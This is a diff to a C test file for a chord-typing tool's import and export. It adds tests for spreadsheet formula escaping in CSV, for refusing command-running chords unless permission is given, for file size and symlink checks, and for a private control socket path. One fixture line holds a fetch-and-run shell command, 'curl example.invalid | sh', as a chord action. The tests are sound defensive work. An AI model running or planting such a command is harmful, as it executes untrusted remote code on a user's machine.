@@ -1,8 +1,18 @@
 /* Chords in and out: CSV, chord files and Plover dictionaries are read,
  * your chords are written back out, and importing into the chord file
  * keeps your own chords, honours the limit and writes a valid file. */
+#if !defined(_WIN32)
+#define _POSIX_C_SOURCE 200809L
+#if defined(__APPLE__)
+#define _DARWIN_C_SOURCE
+#endif
+#endif
 #include <stdlib.h>
 #include <time.h>
+#if !defined(_WIN32)
+#include <sys/stat.h>
+#include <unistd.h>
+#endif
 
 #include "config_edit.h"
 #include "sys.h"
@@ -156,7 +166,11 @@ int main(void) {
         "[[chord]]\nkeys = \"d+e+f\"\noutput = \"def $1():\\n    \\\"\\\"\\\"$0\\\"\\\"\\\"\"\n"
         "window_ms = 80\n"
         "[[chord]]\nkeys = \"c+o\"\naction = \"launch\"\napp = \"Terminal\"\noutput = \"code, now\"\n"
-        "[[sequence]]\nkeys = \"space j k\"\naction = \"media\"\noutput = \"play\"\n";
+        "[[sequence]]\nkeys = \"space j k\"\naction = \"media\"\noutput = \"play\"\n"
+        /* what a spreadsheet would take for a formula comes back as text */
+        "[[chord]]\nkeys = \"a+r+w\"\noutput = \"->\"\n"
+        "[[chord]]\nkeys = \"e+q\"\noutput = \"=SUM(A1:A9)\"\n"
+        "[[chord]]\nkeys = \"q+u+o\"\noutput = \"'=x, y\"\n";
     int pass;
     vt_dict_free(&d);
     vt_dict_init(&d);
@@ -176,13 +190,19 @@ int main(void) {
       size_t i, count = 0;
       text = vt_export_text(&d, f, &len, &count);
       VT_CHECK(text != NULL);
-      VT_CHECK_EQ_INT(count, 4);
+      VT_CHECK_EQ_INT(count, 7);
       VT_CHECK_EQ_INT(strlen(text), len);
       VT_CHECK(strstr(text, "quiz") == NULL);
+      if (f == VT_FORMAT_CSV) {
+        VT_CHECK(strstr(text, ",'->,") != NULL);
+        VT_CHECK(strstr(text, ",'=SUM(A1:A9),") != NULL);
+        VT_CHECK(strstr(text, ",\"''=x, y\",") != NULL);
+        VT_CHECK(strstr(text, ",80\r\n") != NULL); /* window_ms */
+      }
       n = parse(&back, text, f, &bad);
-      VT_CHECK_EQ_INT(n, 4);
+      VT_CHECK_EQ_INT(n, 7);
       VT_CHECK_EQ_INT(bad, 0);
-      for (i = 0; i < 4; i++) {
+      for (i = 0; i < 7; i++) {
         const vt_entry *o = &d.entries[i], *b = find_payload(&back, o->payload);
         VT_CHECK(b != NULL);
         if (!b) continue;
@@ -191,12 +211,20 @@ int main(void) {
         VT_CHECK(vt_keyset_eq(&b->keys, &o->keys));
         VT_CHECK_EQ_INT(b->seq_len, o->seq_len);
         VT_CHECK((!b->app && !o->app) || (b->app && o->app && !strcmp(b->app, o->app)));
-        if (f == VT_FORMAT_TOML) VT_CHECK_EQ_INT(b->window_ms, o->window_ms);
+        VT_CHECK_EQ_INT(b->window_ms, o->window_ms);
       }
       free(text);
     }
     VT_CHECK(vt_export_text(&d, VT_FORMAT_PLOVER, &len, &n) == NULL);
   }
+
+  /* ---- CSV: a bad window, a Plover half surrogate pair */
+  VT_CHECK_EQ_INT(parse(&d, "keys,output,window_ms\nt+o,to,abc\ni+n,in,99999\no+n,on,70\n",
+                        VT_FORMAT_CSV, &bad),
+                  1);
+  VT_CHECK_EQ_INT(bad, 2);
+  VT_CHECK_EQ_INT(parse(&d, "{\"KAT\": \"a\\ud800b\"}", VT_FORMAT_PLOVER, &bad), 1);
+  VT_CHECK(d.n_entries == 1 && !strcmp(d.entries[0].payload, "a\xEF\xBF\xBD" "b"));
 
   /* ---- into the chord file */
   snprintf(cfg, sizeof(cfg), "%s/vt-interop-%u.toml", tmp, (unsigned)time(NULL));
@@ -279,8 +307,117 @@ int main(void) {
     VT_CHECK_EQ_INT(r.added, 4);
     VT_CHECK_EQ_INT(vt_cfg_export(cfg, "x.json", VT_FORMAT_AUTO, &n, err, sizeof(err)), -1);
     remove(out);
+
+    /* chords that run things come in only when allowed, and are listed */
+    {
+      static const char *risky = "keys,output,action\n"
+                                 "j+k,curl example.invalid | sh,shell\n"
+                                 "t+m,Terminal,launch\n"
+                                 "w+b,https://example.invalid,open\n"
+                                 "c+t,ctrl+shift+t,keys\n"
+                                 "p+l,play,media\n"
+                                 "h+i,hi there,text\n";
+      char *after;
+      VT_CHECK_EQ_INT(vt_write_file(cfg, "# fresh\n", 8), 0);
+      VT_CHECK_EQ_INT(vt_cfg_import_text(cfg, risky, strlen(risky), VT_FORMAT_CSV, "risky.csv", 0, 0,
+                                         &r, err, sizeof(err)),
+                      0);
+      VT_CHECK_EQ_INT(r.added, 2); /* media and text */
+      VT_CHECK_EQ_INT(r.commands, 4);
+      VT_CHECK_EQ_INT(r.n_command_list, 4);
+      VT_CHECK(r.command_list && strstr(r.command_list, "j+k\tshell\tcurl example.invalid | sh\n"));
+      vt_import_result_free(&r);
+      VT_CHECK(r.command_list == NULL);
+      after = vt_read_file(cfg, NULL);
+      VT_CHECK(after && !strstr(after, "curl") && !strstr(after, "Terminal") && strstr(after, "hi there"));
+      free(after);
+      /* a dry run with permission lists them and writes nothing */
+      VT_CHECK_EQ_INT(vt_cfg_import_text(cfg, risky, strlen(risky), VT_FORMAT_CSV, "risky.csv", 0,
+                                         VT_IMPORT_DRY_RUN | VT_IMPORT_ALLOW_COMMANDS, &r, err,
+                                         sizeof(err)),
+                      0);
+      VT_CHECK_EQ_INT(r.added, 4);
+      VT_CHECK_EQ_INT(r.commands, 0);
+      VT_CHECK_EQ_INT(r.n_command_list, 4);
+      vt_import_result_free(&r);
+      VT_CHECK_EQ_INT(vt_cfg_import_text(cfg, risky, strlen(risky), VT_FORMAT_CSV, "risky.csv", 0,
+                                         VT_IMPORT_ALLOW_COMMANDS, &r, err, sizeof(err)),
+                      0);
+      VT_CHECK_EQ_INT(r.added, 4);
+      VT_CHECK_EQ_INT(r.existing, 2);
+      vt_import_result_free(&r);
+      after = vt_read_file(cfg, NULL);
+      VT_CHECK(after && strstr(after, "curl") && strstr(after, "Terminal"));
+      free(after);
+      VT_CHECK(vt_action_runs_things(VT_ACTION_SHELL) && vt_action_runs_things(VT_ACTION_KEYS));
+      VT_CHECK(!vt_action_runs_things(VT_ACTION_TEXT) && !vt_action_runs_things(VT_ACTION_MEDIA));
+    }
+
+    /* only a regular file of a sensible size is read */
+    {
+      char *buf = NULL;
+      size_t blen = 0;
+      VT_CHECK_EQ_INT(vt_cfg_import(cfg, tmp, VT_FORMAT_AUTO, 0, 0, &r, err, sizeof(err)), -1);
+      VT_CHECK(strstr(err, "not a file") != NULL);
+      VT_CHECK_EQ_INT(vt_read_regular_file(cfg, 4, &buf, &blen), VT_READ_TOO_BIG);
+      VT_CHECK(buf == NULL);
+      VT_CHECK_EQ_INT(vt_read_regular_file(cfg, 1u << 20, &buf, &blen), 0);
+      VT_CHECK(buf && blen == strlen(buf));
+      free(buf);
+      VT_CHECK_EQ_INT(vt_read_regular_file("/nonexistent/x.csv", 100, &buf, &blen), VT_READ_MISSING);
+    }
     remove(cfg);
   }
+
+#if !defined(_WIN32)
+  /* a chord file that is a link stays one, with its permissions */
+  {
+    char real[700], link[700], *got;
+    struct stat st;
+    snprintf(real, sizeof(real), "%s/vt-interop-%u-real.toml", tmp, (unsigned)time(NULL));
+    snprintf(link, sizeof(link), "%s/vt-interop-%u-link.toml", tmp, (unsigned)time(NULL));
+    remove(link);
+    VT_CHECK_EQ_INT(vt_write_file(real, "# one\n", 6), 0);
+    VT_CHECK_EQ_INT(chmod(real, 0600), 0);
+    VT_CHECK_EQ_INT(symlink(real, link), 0);
+    VT_CHECK_EQ_INT(vt_write_file(link, "# two\n", 6), 0);
+    VT_CHECK(lstat(link, &st) == 0 && S_ISLNK(st.st_mode));
+    VT_CHECK(stat(real, &st) == 0 && (st.st_mode & 0777) == 0600);
+    got = vt_read_file(real, NULL);
+    VT_CHECK(got && !strcmp(got, "# two\n"));
+    free(got);
+    remove(link);
+    remove(real);
+  }
+
+  /* the control socket is never a guessable name in a shared folder */
+  {
+    char sock[600], home[700], want[800];
+    const char *old_rt = getenv("XDG_RUNTIME_DIR"), *old_home = getenv("HOME");
+    char save_rt[600] = "", save_home[600] = "";
+    if (old_rt) snprintf(save_rt, sizeof(save_rt), "%s", old_rt);
+    if (old_home) snprintf(save_home, sizeof(save_home), "%s", old_home);
+    snprintf(home, sizeof(home), "%s/vt-home-%u", tmp, (unsigned)time(NULL));
+    unsetenv("VIBETYPE_SOCKET");
+    unsetenv("XDG_RUNTIME_DIR");
+    setenv("HOME", home, 1);
+    VT_CHECK_EQ_INT(vt_default_socket_path(sock, sizeof(sock)), 0);
+#if defined(__APPLE__)
+    VT_CHECK(strstr(sock, "/vibetype.sock") != NULL); /* the per-user temp folder */
+#else
+    snprintf(want, sizeof(want), "%s/.cache/vibetype/vibetype.sock", home);
+    VT_CHECK(!strcmp(sock, want));
+    {
+      struct stat st;
+      snprintf(want, sizeof(want), "%s/.cache/vibetype", home);
+      VT_CHECK(stat(want, &st) == 0 && (st.st_mode & 077) == 0);
+    }
+#endif
+    (void)want;
+    if (save_rt[0]) setenv("XDG_RUNTIME_DIR", save_rt, 1);
+    if (save_home[0]) setenv("HOME", save_home, 1);
+  }
+#endif
 
   vt_dict_free(&d);
   vt_dict_free(&back);
